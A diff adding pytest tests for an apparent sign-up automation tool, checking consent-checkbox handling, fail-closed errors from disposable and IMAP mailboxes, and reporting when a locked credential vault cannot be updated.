+             X("r", names=["I am a resident of the EU"], required=True),
+             X("g", names=["I agree *"]),
+             X("o", names=["I agree"]),
+             X("t", names=["I accept the Terms of Use and the Privacy Policy"], required=True)]
+    for ok in (True, False):
+        p = signup.plan(S([F("e", "email"), F("p", "password")], boxes), terms_ok=ok)
+        assert [b.k for b in p.terms] == ["t"] and p.terms_blocked is (not ok)
+        assert p.asked == [signup.label(b) for b in boxes if b.k in "marg"]
+
+
+def test_a_mailbox_answer_scout_cannot_read_fully_is_an_error(mailbox):
+    """F7, probe 7a: mail.tm listing a message without an id, or a message with nothing in it."""
+    from scout.net import http_client
+    p = FakeMailTm(ctx())
+    with http_client(False) as c:
+        box = p.create(c)
+        deliver(box.address, "Confirm", "text", "<p>x</p>")
+        Mail.shape = "noid"
+        with pytest.raises(signup.MailboxError, match="message without an id.*mailbox_check.py"):
+            p.list_ids(c, box)
+        Mail.shape = "empty"
+        [mid] = p.list_ids(c, box)
+        with pytest.raises(signup.MailboxError, match="no text, html or subject"):
+            p.read(c, box, mid)
+
+
+def test_the_own_mailbox_starts_from_uidnext_and_fails_closed(monkeypatch):
+    """F7, probe 7b, and I1: SEARCH and FETCH failures are MailboxErrors with the cause and the fix; the start is
+    UIDNEXT (or `UID SEARCH *`), never a search of every message."""
+    v.Vault().add(v.make_entry("mail", domains=["mail.example.org"], username="me@mail.example.org",
+                               password="FAKE-mail-pw-1", mail={"imap": "imap.mail.example.org"}))
+    FakeImap.messages, FakeImap.logins, FakeImap.fail = {7: mime("old", "old", "<p>old</p>")}, [], ""
+    FakeImap.uidnext, FakeImap.searches = 12, []
+    monkeypatch.setattr(signup.OwnMailbox, "imap_factory", FakeImap)
+    p = signup.provider_for("own", tor=False, remember=lambda value, kind: None)
+    box = p.create(None)
+    assert box.since == "11" and FakeImap.searches == []
+    FakeImap.uidnext = None
+    assert p.create(None).since == "7" and FakeImap.searches == ["*"]
+    FakeImap.fail = "search"
+    with pytest.raises(signup.MailboxError, match="failed a UID SEARCH.*Fix:"):
+        p.list_ids(None, box)
+    FakeImap.fail = "fetch"
+    with pytest.raises(signup.MailboxError, match="failed a UID FETCH.*Fix:"):
+        p.read(None, box, "7")
+
+
+def test_a_vault_that_cannot_be_updated_after_the_submit_is_said():
+    """F8, probe 8: the outcome's vault mark could not be written: the reason says so, and the user is told."""
+    from scout import redact
+
+    class Flaky:
+        fail = False
+
+        def add(self, e, replace=False):
+            if Flaky.fail:
+                raise v.VaultError("the vault file is locked by another process")
+
+        def remove(self, site):
+            pass
+    entry = v.Entry(site="shop.example", domains=("shop.example",), username="u@mailbox.example", password="FAKE-pw")
+    s = signup.SignUp(None, entry, approve=lambda a: True, provider=None, tor=False, secrets=redact.Secrets(),
+                      guard=None, register=signup.Register(), store=Flaky(), task_id="t1", terms_ok=False)
+    Flaky.fail = True
+    assert s._save_entry() is False and "locked" in s.vault_problem
+    Flaky.fail = False
+    assert s._save_entry() is True and s.vault_problem is None           # reset at the start of each write
+    Flaky.fail = True
+    r = signup.Result(True, "confirmed", "the confirmation link was accepted", signup.NEXT_SIGNED, submitted=True)
+    s._settle(r)
+    assert "could not be updated" in r.reason and "still says pending" in r.reason and r.notes
+    assert r.entry == "shop.example" and register()["shop.example"]["outcome"] == "confirmed"
